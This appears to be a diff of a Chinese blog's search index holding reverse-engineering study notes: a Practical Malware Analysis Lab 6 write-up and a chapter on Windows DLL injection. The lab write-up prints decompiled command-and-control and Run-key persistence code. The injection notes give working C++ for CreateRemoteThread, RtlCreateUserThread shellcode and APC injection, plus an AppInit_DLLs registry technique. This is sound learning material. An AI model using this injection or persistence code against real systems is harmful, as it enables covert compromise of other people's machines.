-void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case &#x27;a&#x27;:      CreateDirectoryA(PathName, 0);            // C:\Temp      break;    case &#x27;b&#x27;:      CopyFileA(lpExistingFileName, Data, 1);   //C:\Temp\cc.exe      break;    case &#x27;c&#x27;:      DeleteFileA(Data);                        // C:\Temp\cc.exe      break;    case &#x27;d&#x27;:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);// SubKey          db &#x27;Software\Microsoft\Windows\CurrentVersion\Run&#x27;,0      if ( RegSetValueExA(phkResult, loc_407168, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);         // Error 3.1: Could not set Registry value      break;    case &#x27;e&#x27;:      Sleep(0x186A0u);                          // 100,000ms      break;    default:      printf_401271(aError32NotAVal);           // Error 3.2: Not a valid command provided      break;  &#125;&#125;
-
-Q5：在这个恶意代码中有什么本地特征？
-本地存在文件 C:\Temp\cc.exe；
-注册表HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置一个值C:\Temp\cc.exe；
-
-Q6：这个恶意代码的目的是什么？访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
-
-“a”:在路径 C:\Temp中创建一个文件；
-“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-“c”:删除 C:\Temp\cc.exe；
-“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-“e”:休眠100000ms；
-
-Lab6-4Q1：在实验6-3和6-4的main函数中的调用之间的关系的区别是什么？加了一个循环判断的机制。
-基本分析后的main函数：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  int i; // [esp+0h] [ebp-Ch]  char v5; // [esp+4h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  for ( i = 0; i &lt; 1440; ++i )  &#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-Q2：什么新的代码结构已经被添加到main中？for循环结构。
-Q3：这个实验的解析HTML的函数和前面实验中的那些有什么区别？将User—Agent的参数szAgent的存储方式由全局变量变成了局部变量，并且szAgent中会含有当前已经运行时间的信息。
-对比后可以发现多了一行，将aInternetExplor的值输入到参数szAgent中：
-sprintf(&amp;szAgent, aInternetExplor, a1); //Internet Explorer 7.50/pma%d
-
-汇编：
-.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 sub     esp, 230h.text:00401049                 mov     eax, [ebp+arg_0].text:0040104C                 push    eax.text:0040104D                 push    offset aInternetExplor ; &quot;Internet Explorer 7.50/pma%d&quot;.text:00401052                 lea     ecx, [ebp+szAgent].text:00401055                 push    ecx             ; char *.text:00401056                 call    _sprintf
-
-也可以看到szAgent的存储方式为[ebp+szAgent]，为局部变量。
-Q4：这个程序会运行多久？（假设它已经连接到互联网。）会运行1440分钟，即1天。
-循环体运行一次会休眠60秒，运行1440次就是1440分钟：
-for ( i = 0; i &lt; 1440; ++i )&#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);&#125;
-
-Q5：在这个恶意代码中有什么新的基于网络的迹象吗？有，新的基于网络的迹象就是这个程序运行时间会写在User-Agent里面，我们可以通过这个来确定这个程序已经运行了多少分钟。
-Q6：这个恶意代码的目的是什么？和Lab6-3中的恶意代码的目的基本一致，不过会有持续时间1 day：
-访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
-
-“a”:在路径 C:\Temp中创建一个文件；
-“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-“c”:删除 C:\Temp\cc.exe；
-“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-“e”:休眠100000ms；
-
 ]]></content>
       <categories>
         <category>恶意代码分析实战</category>
@@ -13079,6 +12965,120 @@ Q4：一旦这个恶意代码被安装，你如何移除它？无法直接移除
 
 
 Reference Documents
+]]></content>
+      <categories>
+        <category>恶意代码分析实战</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>恶意代码分析实战 Lab6</title>
+    <url>/2023/10/16/lab6/</url>
+    <content><![CDATA[Lab6-1Q1：在main函数调用的唯一子过程中发现的主要代码结构是什么？主要是对0x401000处的函数返回值进行一个if判断。
+.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 push    ecx.text:00401044                 call    sub_401000.text:00401049                 mov     [ebp+var_4], eax.text:0040104C                 cmp     [ebp+var_4], 0.text:00401050                 jnz     short loc_401056.text:00401052                 xor     eax, eax.text:00401054                 jmp     short loc_40105B.text:00401056 loc_401056:                             ; CODE XREF: _main+10↑j.text:00401056                 mov     eax, 1.text:0040105B.text:0040105B loc_40105B:                             ; CODE XREF: _main+14↑j.text:0040105B                 mov     esp, ebp.text:0040105D                 pop     ebp.text:0040105E                 retn.text:0040105E _main           endp.text:0040105E
+
+[ebp+var_4]存储的是0x401000函数的返回值，eax存储main函数得返回值，这里判断0x401000函数的返回值是否为0，是0则main的函数返回0，不是则返回1。
+Q2：位于0x40105F的子过程是什么？0x40105F是printf函数。
+该函数调用方式：sub_40105F(aSuccessInterne, v1);
+aSuccessInterne是一段提示字符串：“Success: Internet Connection”，v1是判断网络是否连接的标识位。
+0x40105F是0x401000中调用的子函数，其伪代码如下：
+int __cdecl sub_40105F(int a1, int a2)&#123;  int v2; // edi  int v3; // ebx  v2 = _stbuf(&amp;stru_407098);  v3 = sub_401282(&amp;stru_407098, a1, &amp;a2);  _ftbuf(v2, &amp;stru_407098);  return v3;&#125;
+
+_stbuf用于初始化一片缓冲区，_ftbuf与之类似，是用于线程安全的处理，sub_401282实则为_output函数，用于可变参数列表的处理，这里的分析可以通过stru_407098的内容推测：
+.data:00407098 ; FILE stru_407098.data:00407098 stru_407098     FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;
+
+FILE实则为_IO_FILE的结构，FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;指向的是stdout标准输入流，所以可以推测出sub_40105F为printf函数。
+Q3：这个程序的目的是什么？检测系统能否连接网络，是则打印”Success: Internet Connection”，不是则打印”Error 1.1: No Internet”。
+Lab6-2Q1：main函数调用的第一个子过程执行了什么操作？与lab6-1中0x401000函数一样，判断系统是否连接网络，是则返回1，不能则返回0，并打印出网络状态的信息。
+.text:00401000                 push    ebp.text:00401001                 mov     ebp, esp.text:00401003                 push    ecx.text:00401004                 push    0               ; dwReserved.text:00401006                 push    0               ; lpdwFlags.text:00401008                 call    ds:InternetGetConnectedState.text:0040100E                 mov     [ebp+var_4], eax.text:00401011                 cmp     [ebp+var_4], 0.text:00401015                 jz      short loc_40102B.text:00401017                 push    offset aSuccessInterne ; &quot;Success: Internet Connection\n&quot;.text:0040101C                 call    printf.text:00401021                 add     esp, 4.text:00401024                 mov     eax, 1.text:00401029                 jmp     short loc_40103A.text:0040102B ; ---------------------------------------------------------------------------.text:0040102B.text:0040102B loc_40102B:                             ; CODE XREF: chk_con_401000+15↑j.text:0040102B                 push    offset aError11NoInter ; &quot;Error 1.1: No Internet\n&quot;.text:00401030                 call    printf.text:00401035                 add     esp, 4.text:00401038                 xor     eax, eax.text:0040103A.text:0040103A loc_40103A:                             ; CODE XREF: chk_con_401000+29↑j.text:0040103A                 mov     esp, ebp.text:0040103C                 pop     ebp.text:0040103D                 retn.text:0040103D chk_con_401000  endp
+
+Q2：位于0x40117F的子过程是什么？与Lab6-1中2的函数一样，为printf函数。
+Q3：被main函数调用的第二个子过程做了什么？首先call InternetOpenA(szAgent,0,0,0,0)：
+.text:00401049                 push    0               ; dwFlags.text:0040104B                 push    0               ; lpszProxyBypass.text:0040104D                 push    0               ; lpszProxy.text:0040104F                 push    0               ; dwAccessType.text:00401051                 push    offset szAgent  ; &quot;Internet Explorer 7.5/pma&quot;.text:00401056                 call    ds:InternetOpenA
+
+返回值传给[ebp+hInternet]：
+.text:0040105C                 mov     [ebp+hInternet], eax
+
+呼叫InternetOpenUrlA(hInternet,szUrl,0,0,0,0)，hInternet&#x3D;[ebp+hInternet]：
+.text:0040105C                 mov     [ebp+hInternet], eax.text:0040105F                 push    0               ; dwContext.text:00401061                 push    0               ; dwFlags.text:00401063                 push    0               ; dwHeadersLength.text:00401065                 push    0               ; lpszHeaders.text:00401067                 push    offset szUrl    ; &quot;http://www.practicalmalwareanalysis.com&quot;....text:0040106C                 mov     eax, [ebp+hInternet].text:0040106F                 push    eax             ; hInternet.text:00401070                 call    ds:InternetOpenUrlA
+
+判断InternetOpenUrlA返回值是否为0：
+.text:004010B7                 mov     [ebp+var_4], eax.text:004010BA                 cmp     [ebp+var_4], 0.text:004010BE                 jnz     short loc_4010E5
+
+这个if判断语句使用伪代码看比较方便：
+if ( hFile )  &#123;    v9 = InternetReadFile(hFile, &amp;Buffer, 0x200u, &amp;dwNumberOfBytesRead);    if ( v9 )    &#123;      if ( Buffer != 60 || v2 != 33 || v3 != 45 || v4 != 45 )// &lt;!--      &#123;        printf_40117F(aError23FailToG);        result = 0;      &#125;      else      &#123;        result = v5;      &#125;    &#125;    else    &#123;      printf_40117F(aError22FailToR);      InternetCloseHandle(hInternet);      InternetCloseHandle(hFile);      result = 0;    &#125;  &#125;  else  &#123;    printf_40117F(aError21FailToO);    InternetCloseHandle(hInternet);    result = 0;  &#125;  return result;
+
+若能打开 “http://www.practicalmalwareanalysis.com/cc.htm“ 这个网页，将返回的html数据包中的0x200长度的数据存在Buffer中，并将Buffer的内容与60,33,45,45这几个ascii的值进行比较，翻译为字符串即是”&lt;””!””-“”-“，为html语句的注释符号，没有注释符就打印错误信息，有则将ebp+var_20C处的局部变量作为返回值返回给上级调用。
+Q4：在这个子过程中使用了什么类型的代码结构？该函数调用了InternetReadFile函数，将打开的网站的返回包中的数据存到Buffer中，将Buffer中的注释部分解析出来。
+Q5：在这个程序中有任何基于网络的特征的指示吗？前文函数使用的参数的字符串：
+.data:004070C4 szUrl           db &#x27;http://www.practicalmalwareanalysis.com/cc.htm&#x27;,0..................data:004070F4 szAgent         db &#x27;Internet Explorer 7.5/pma&#x27;,0
+
+访问一个网址 http://www.practicalmalwareanalysis.com ，并使用Internet Explorer 7.5&#x2F;pma 作为http包中的 User-Agent。
+这个恶意代码的目的是什么？整体框架如下：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_40117F(aSuccessParsedC, v4);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+首先判断是否可以连接网络，可以则访问 http://www.practicalmalwareanalysis.com 这个网站，并将返回包中的注释解析，输出为“Success: Parsed command is %c”的形式，最后休眠60000ms然后关闭程序。
+Lab6-3Q1：比较在main函数于实验6-2的mian函数的调用。从main中调用的新的函数是什么？位于0x401130的函数是新出现的：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_if_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_401271(aSuccessParsedC, v4);    sub_401130(v4, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+Q2：这个新的函数使用的参数是什么？sub_401130(v4, *argv);
+
+一个是v4，为html注释中解析出的字符，一个为argv[0]，是运行程序时传入的第一个参数，即程序的名字。
+Q3：这个函数包含的主要代码结构是什么？主要结构是一个HKEY局部变量以及一个switch语句。
+void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case 97:      CreateDirectoryA(PathName, 0);      break;    case 98:      CopyFileA(lpExistingFileName, (LPCSTR)Data, 1);      break;    case 99:      DeleteFileA((LPCSTR)Data);      break;    case 100:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);      if ( RegSetValueExA(phkResult, ValueName, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);      break;    case 101:      Sleep(0x186A0u);      break;    default:      printf_401271(aError32NotAVal);      break;  &#125;&#125;
+
+Q4：这个函数能够做什么？
+在路径 C:\Temp中创建一个文件；
+将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+删除 C:\Temp\cc.exe；
+将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+休眠100000ms；
+打印一段讯息；
+
+简单整理如下：
+void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case &#x27;a&#x27;:      CreateDirectoryA(PathName, 0);            // C:\Temp      break;    case &#x27;b&#x27;:      CopyFileA(lpExistingFileName, Data, 1);   //C:\Temp\cc.exe      break;    case &#x27;c&#x27;:      DeleteFileA(Data);                        // C:\Temp\cc.exe      break;    case &#x27;d&#x27;:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);// SubKey          db &#x27;Software\Microsoft\Windows\CurrentVersion\Run&#x27;,0      if ( RegSetValueExA(phkResult, loc_407168, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);         // Error 3.1: Could not set Registry value      break;    case &#x27;e&#x27;:      Sleep(0x186A0u);                          // 100,000ms      break;    default:      printf_401271(aError32NotAVal);           // Error 3.2: Not a valid command provided      break;  &#125;&#125;
+
+Q5：在这个恶意代码中有什么本地特征？
+本地存在文件 C:\Temp\cc.exe；
+注册表HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置一个值C:\Temp\cc.exe；
+
+Q6：这个恶意代码的目的是什么？访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
+
+“a”:在路径 C:\Temp中创建一个文件；
+“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+“c”:删除 C:\Temp\cc.exe；
+“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+“e”:休眠100000ms；
+
+Lab6-4Q1：在实验6-3和6-4的main函数中的调用之间的关系的区别是什么？加了一个循环判断的机制。
+基本分析后的main函数：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  int i; // [esp+0h] [ebp-Ch]  char v5; // [esp+4h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  for ( i = 0; i &lt; 1440; ++i )  &#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+Q2：什么新的代码结构已经被添加到main中？for循环结构。
+Q3：这个实验的解析HTML的函数和前面实验中的那些有什么区别？将User—Agent的参数szAgent的存储方式由全局变量变成了局部变量，并且szAgent中会含有当前已经运行时间的信息。
+对比后可以发现多了一行，将aInternetExplor的值输入到参数szAgent中：
+sprintf(&amp;szAgent, aInternetExplor, a1); //Internet Explorer 7.50/pma%d
+
+汇编：
+.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 sub     esp, 230h.text:00401049                 mov     eax, [ebp+arg_0].text:0040104C                 push    eax.text:0040104D                 push    offset aInternetExplor ; &quot;Internet Explorer 7.50/pma%d&quot;.text:00401052                 lea     ecx, [ebp+szAgent].text:00401055                 push    ecx             ; char *.text:00401056                 call    _sprintf
+
+也可以看到szAgent的存储方式为[ebp+szAgent]，为局部变量。
+Q4：这个程序会运行多久？（假设它已经连接到互联网。）会运行1440分钟，即1天。
+循环体运行一次会休眠60秒，运行1440次就是1440分钟：
+for ( i = 0; i &lt; 1440; ++i )&#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);&#125;
+
+Q5：在这个恶意代码中有什么新的基于网络的迹象吗？有，新的基于网络的迹象就是这个程序运行时间会写在User-Agent里面，我们可以通过这个来确定这个程序已经运行了多少分钟。
+Q6：这个恶意代码的目的是什么？和Lab6-3中的恶意代码的目的基本一致，不过会有持续时间1 day：
+访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
+
+“a”:在路径 C:\Temp中创建一个文件；
+“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+“c”:删除 C:\Temp\cc.exe；
+“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+“e”:休眠100000ms；
+
 ]]></content>
       <categories>
         <category>恶意代码分析实战</category>
@@ -13466,6 +13466,116 @@ D&#x3D;0x7654321
       </tags>
   </entry>
   <entry>
+    <title>note20200629</title>
+    <url>/2023/10/16/note20200629/</url>
+    <content><![CDATA[notes about chapter12DLL注入通过干预输入表处理过程加载目标DLL输入表相关
+输入函数调用
+
+PE文件内部有一组数据结构，对应于被输入的DLL，每一个这样的结构都给出了输入的DLL的名称并指向一组函数指针。这组函数指针为IAT（输入地址表），每一个被引入的API在IAT里都有保留的位置，API被Windows加载器在该位置写入输入函数的地址。
+一旦模块被载入，IAT中将包含要调用的输入函数的地址。
+默认情况下，输入API的调用采用下列这种低效的形式：
+    Call 00401164    ............:00401164    Jmp dword ptr [00402010]
+
+
+
+可以在编写程序时使用一个前缀”__declspec(dllimport)”来告诉编译器这个函数来自另外一个DLL，这样上述指令就会变成：
+Call dword ptr [00402010]
+
+示例如下：
+__declpec(dllimport) void Foo(void);
+
+
+输入表的结构
+
+PE文件头的可选映像头中，数据目录表的第二个成员指向输入表。输入表以一个IMAGE_IMPORT_DESCRIPTOR(IID)数组开始。每个被PE文件隐式链接的DLL都有一个IID，在这个数组中，没有字段指出这个数组的项数，但是每个元素的最后一个单元是NULL，可以由此计算数组的项数。IID结构：
+IMAGE_IMPORT_DESCRIPTOR STRUCT    union                              ;00h            Characteristics    DWORD ?            OriginalFirstThunk DWORD ?     end    TimeDateStamp              DWORD ? ;04h    ForwardChain               DWORD ? ;08h    Name                       DWORD ? ;0Ch    FirstThunk                 DWORD ? ;10hIMAGE_IMPORT_DESCRIPTOR ENDS
+
+
+OriginalFirstThunk(Characteristics)：包含指向输入名称表(INT)的RVA。INT(IMAGE_THUNK_DATA结构数组)指向IMAGE_IMPORT_BY_NAME结构，数组以一个内容为0的IMAGE_THUNK_DATA结构结束。
+TimeDateStamp：一个32位的时间标志。
+ForwardChain：第一个被专向的API的索引，一般为0.在一个程序引用DLL中的APOI，而这个API又在引用其他的DLL的API时使用。
+Name：DLL名字的指针，是一个以”00”结尾的ASCII字符的RVA地址。
+FirstThunk：包含指向输入表地址(IAT)的RVA。IAR是一个IMAGE_THUNK_DATA结构的数组。
+
+输入API方式：
+
+两种数组都使用了IMAGE_THUNK_DATA结构，IMAGE_THUNK_DATA结构是一个指针大小的联合。每个IMAGE_THUNK_DATA元素对应于一个从可执行文件输入的函数：
+IMAGE_THUNK_DATA STRUCT    union u1        ForwarderString     DWORD ? ;指向一个转向者字符串的RVA        Function            DWORD ? ;被输入的函数的内存地址        Ordinal             DWORD ? ;被输入的API的序数值        AddressOfData       DWORD ? ;指向IMAGE_IMPORT_BY_NAME    endsIMAGE_THUNK_DATA ENDS
+
+IMAGE_IMPORT_BY_NAME结构：
+IMAGE_IMPORT_BY_NAME STRUCT    Hint        WORD ? ;本函数所在DLL的序号    Name        BYTE ? ;含有输入函数的函数名IMAGE_IMPORT_BY_NAME ENDS
+
+
+修改IID进行干预加载情况
+复制一份IID数组
+
+
+
+构造新的IID
+
+
+
+填充新的IID
+
+
+
+修正PE文件头
+
+
+
+清零Bound Import Table
+
+
+使用PEidtor直接添加输入表
+
+改变程序流程使其主动加载DLLCreateRemoteThread法在目标进程申请一块内存并向其中写入DLL路径，然后调用CreateRemoteThread在目标进程中创建一个线程。线程的函数地址就是LoadLibraryA(W)，参数就是存放DLL路径的内存指针。这时需要目标进程的4个权限：PROCESS_CREATE_THREAD，PROCESS_QUERY_INFORMATION，PROCESS_VM_OPERATION，PROCESS_VM_WRITE。
+核心函数：
+BOOL WINAPI InjectDllToProcess(DWORD dwTargetPid, LPCTSTR DllPath) &#123;	HANDLE hProc = NULL;	hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, dwTargetPid);//获取PROCESS_ALL_ACCESS权限，没有继承的handle	if (hProc == NULL) &#123;		cout &lt;&lt; &quot;打开目标进程失败!\n&quot;;		return FALSE;	&#125;	LPTSTR psLibFileRemote = NULL;	//开辟buffer存放DLL名称	psLibFileRemote = (LPSTR)VirtualAllocEx(hProc, NULL, lstrlen(DllPath) + 1, MEM_COMMIT, PAGE_READWRITE);//使用MEM_COMMIT表示分配物理空间，PAGE_READWRITE用于在页中读写数据	if (psLibFileRemote == NULL) &#123;		cout &lt;&lt; &quot;页分配失败！\n&quot;;		return FALSE;	&#125;	//使用WriteProcessMemory函数将DLL的路径名复制到远程的内存空间	if (WriteProcessMemory(hProc, psLibFileRemote, (void*)DllPath, lstrlen(DllPath) + 1, NULL) == 0) &#123;//判断页可写		cout &lt;&lt; &quot;页无法写入数据\n&quot;;		return FALSE;	&#125;	//获取LoadLibraryA地址	PTHREAD_START_ROUTINE pfnStartAddr = NULL;	pfnStartAddr = (PTHREAD_START_ROUTINE)GetProcAddress(GetModuleHandle(&quot;Kernel32&quot;), &quot;LoadLibraryA&quot;);	if (pfnStartAddr == NULL) &#123;		cout &lt;&lt; &quot;获取LoadLibraryA地址失败！\n&quot;;		return FALSE;		&#125;	//创建线程，线程内容为LoadLibraryA(psLibFileRemote)	HANDLE hThread = NULL;	hThread = CreateRemoteThread(hProc, NULL, 0, pfnStartAddr, psLibFileRemote, 0, NULL);	if (hThread == NULL) &#123;		cout &lt;&lt; &quot;线程创建失败！\n&quot;;		return FALSE;	&#125;	cout &lt;&lt; &quot;DLL注入成功！\n&quot;		&lt;&lt;&quot;DLL &quot;&lt;&lt;DllPath&lt;&lt;&quot; 注入进程 &quot;&lt;&lt;dwTargetPid&lt;&lt;&quot;\n&quot;;	return TRUE;&#125;
+
+Hint：64位注入64位，32位注入32位。。。。。
+RtlCreateUserThread与CreateRemoteThread不同，RtlCreateUserThread的使用最后需要自己结束创建的线程。因为CreateRemoteThread函数有kernel32.dll中的函数关闭相关线程，而RtlCreateUserThread无。
+关闭的shellcode：
+__declspec(naked)//标记为汇编VOID ShellCodeFun(VOID)&#123;	__asm &#123;		call Loop1	Loop1:		pop ebx		sub ebx,5		push dword ptr ds:[ebx+0x24]//lpParameter		call dword ptr ds:[ebx+0x20]//lpThreadStartRoutine		xor eax,eax		push eax		push -2		call dword ptr ds:[ebx+0x28]//AddrOfZwTerminateThread		nop	&#125;&#125;
+
+注入的核心代码：
+HANDLE RtlCreateRemoteThread(	IN  HANDLE hProcess,	IN  LPSECURITY_ATTRIBUTES lpThreadAttributes,	IN  DWORD dwStackSize,	IN  LPTHREAD_START_ROUTINE lpStartAddress,	IN  LPVOID lpParameter, 	IN  DWORD dwCreationFlags, 	OUT LPDWORD lpThreadId 	)&#123;    NTSTATUS status = STATUS_SUCCESS;     CLIENT_ID Cid; 	HANDLE hThread = NULL ;	SIZE_T dwIoCnt = 0 ;	    if (hProcess == NULL		|| lpStartAddress == NULL)    &#123;        return NULL;    &#125;	    //获取Native API函数地址     RtlCreateUserThread =(PCreateThread)GetProcAddress(GetModuleHandle(&quot;ntdll&quot;),&quot;RtlCreateUserThread&quot;); 	    if(RtlCreateUserThread == NULL)    &#123;         return NULL;    &#125;	//在目标进程中申请内存写入ShellCode	PBYTE pMem = (PBYTE)VirtualAllocEx(hProcess,NULL,0x1000,MEM_COMMIT,PAGE_EXECUTE_READWRITE);	if (pMem == NULL)	&#123;		return NULL;	&#125;		printf(&quot;[*] pMem = 0x%p\n&quot;,pMem);		//构造并填充INJECT_DATA	INJECT_DATA Data;	ZeroMemory(&amp;Data,sizeof(INJECT_DATA));	PrepareShellCode(Data.ShellCode);	Data.lpParameter = lpParameter;	Data.lpThreadStartRoutine = lpStartAddress;	Data.AddrOfZwTerminateThread = GetProcAddress(GetModuleHandle(&quot;ntdll&quot;),&quot;ZwTerminateThread&quot;); 		//写入ShellCode	if (!WriteProcessMemory(hProcess,pMem,&amp;Data,sizeof(INJECT_DATA),&amp;dwIoCnt))	&#123;		printf(&quot;[-] WriteProcessMemory Failed!\n&quot;);		VirtualFreeEx(hProcess,pMem,0,MEM_RELEASE);		return NULL;	&#125;		printf(&quot;[*] ShellCode Write OK.\n&quot;);    status = RtlCreateUserThread(		hProcess,		lpThreadAttributes,	//ThreadSecurityDescriptor		TRUE,	//CreateSuspend		0,		//ZeroBits		dwStackSize,		//MaximumStackSize 		0,		//CommittedStackSize 		(PUSER_THREAD_START_ROUTINE)pMem,//pMem开头就是Shellcode		NULL,		&amp;hThread,		&amp;Cid);		if (status &gt;= 0)	&#123;		printf(&quot;[*] 线程创建成功!\n&quot;);		if (lpThreadId != NULL)		&#123;			*lpThreadId = (DWORD)Cid.UniqueThread;		&#125;		if (!(dwCreationFlags &amp; CREATE_SUSPENDED))		&#123;			ResumeThread(hThread);		&#125;	&#125;	    return hThread;   &#125;	
+
+APC注入法使用用户态的APC，即在进程其他线程从等待状态苏醒时，将APC嵌入使系统执行APC过程，前面的思路与CreateRemoteThread注入相同，然后对目标进程的每个线程使用QueueUserAPC函数进行注入。
+核心代码：
+DWORD inject_module_to_process_by_pid(DWORD process_pid, char*dll_full_path) &#123;	SIZE_T st_size = 0;	BOOL b_status = FALSE;	LPVOID lp_data = NULL;	SIZE_T path_len = lstrlen(dll_full_path) + 1;	HANDLE h_process = OpenProcess(PROCESS_ALL_ACCESS, FALSE, process_pid);	if (h_process) &#123;		//分配空间		lp_data = VirtualAllocEx(h_process, NULL, path_len, MEM_COMMIT, PAGE_READWRITE);		if (lp_data) &#123;			b_status = WriteProcessMemory(h_process,lp_data,dll_full_path,path_len,&amp;st_size);		&#125;		else &#123;			cout &lt;&lt; &quot;空间分配失败！错误代码：&quot; &lt;&lt; GetLastError() &lt;&lt; endl;			return FALSE;		&#125;		CloseHandle(h_process);	&#125;	if (b_status == FALSE) &#123;		cout &lt;&lt; &quot;获取DLL完整字符串失败！错误代码：&quot; &lt;&lt; GetLastError() &lt;&lt; endl;		return FALSE;	&#125;	//创建线程快照	THREADENTRY32 te32 = &#123; sizeof(THREADENTRY32) &#125;;	HANDLE thread_snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);	if (thread_snap == INVALID_HANDLE_VALUE) &#123;		cout &lt;&lt; &quot;线程快照获取失败！错误代码：&quot; &lt;&lt; GetLastError() &lt;&lt; endl;		return FALSE;	&#125;	//获取所有线程，并向所有线程添加APC	if (Thread32First(thread_snap, &amp;te32)) &#123;		do&#123;			if (te32.th32OwnerProcessID == process_pid) &#123;//判断当前线程是否属于目标进程				HANDLE h_thread = OpenThread(THREAD_ALL_ACCESS, FALSE, te32.th32ThreadID);				if (h_thread) &#123;					//向线程添加用户态APC：LoadLibraryA(dll_full_path)					DWORD dw_ret = QueueUserAPC((PAPCFUNC)LoadLibraryA, h_thread, (ULONG_PTR)lp_data);					if (dw_ret &gt; 0)						b_status = TRUE;					CloseHandle(h_thread);				&#125;			&#125;		&#125; while (Thread32Next(thread_snap, &amp;te32));	&#125;	CloseHandle(thread_snap);	return b_status;&#125;
+
+SetThreadContext法正在执行的线程被SuspendThread暂停后，向线程中写入shellcode，把线程的CONTEXT的eip设置为shellcode的地址，当执行ResumeThread时，就会执行shellcode。
+内核中通过HOOK&#x2F;Notify干预执行流程与修改线程CONTEXT类似。如系统服务NtResumeThread，当线程恢复执行时，写入shellcode然后修改CONTEXT即可。
+纯WriteProcessMemory法
+创建进程时注入；
+将DLL注入到运行的进程中；
+
+使用系统机制加载DLLSetWindowHookEx消息钩子注入钩子类型以及适用时期：
+
+使用在SetWindowsHookEx函数中的idHook参数：
+HHOOK SetWindowsHookEx(	int idHook,	HOOKPROC lpfn,	HINSTANCE hMod,	DWORD dwThreadId);
+
+将dwThreadId设置为0，安装一个全局钩子，指定第三个参数hMod。系统在调用HOOKPROC的函数时，发现目标DLL未加载就会去加载。
+AppInit_DLLs注册表注入修改：
+HKEY LOCAL MACHINE\Software\Microsof七\Windows NT\CurrentVersion\Windows\Appinit—DLLs 
+
+值为指定DLL，当进程加载User32.dll，也会加载这个DLL。
+输入法注入实质是使用IME写相关DLL，并伪装成输入法，系统安装后就会触发注入。
+ShimEngine注入ShimEngine引擎是Windows向下兼容AOPI而设置的引擎，该引擎默认使用ShimEng.dll，可以仿写该DLL来进行注入。
+
+实测实用性不高，安全软件各种报警。。。
+
+Explorer Shell扩展注入即鼠标右键的COM DLL，注册为Shell扩展后，所有调用Shell的接口的进程都会调用它。
+]]></content>
+      <categories>
+        <category>《加密与解密》笔记</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+        <tag>逆向</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>note20200821</title>
     <url>/2023/10/16/note20200821/</url>
